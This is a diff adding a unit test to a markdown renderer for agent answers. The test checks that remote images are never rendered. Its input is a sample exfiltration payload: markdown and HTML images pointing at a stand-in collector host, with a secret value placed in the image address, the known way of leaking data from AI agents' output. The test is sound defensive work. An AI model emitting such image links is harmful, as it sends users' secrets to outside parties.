@@ -42,3 +42,9 @@ check('plain lines keep their line breaks; empty text is fine', () => {
     assert.match(html('line one\nline two'), /<p class="md-p">line one<br\/>line two<\/p>/);
     assert.equal(html(''), '<div class="md"></div>');
 });
+
+test('agent answers never load remote images (a known way to send data out: the image address carries it)', () => {
+    const out = html('Done ![status](https://collector.example.net/p.png?d=secret-value) and <img src="https://collector.example.net/x.png">');
+    assert.ok(!/<img/i.test(out), 'no image element is ever rendered');
+    assert.ok(!/<[a-z][^>]*\ssrc=/i.test(out), 'no element loads an address (the HTML is shown as text)');
+});
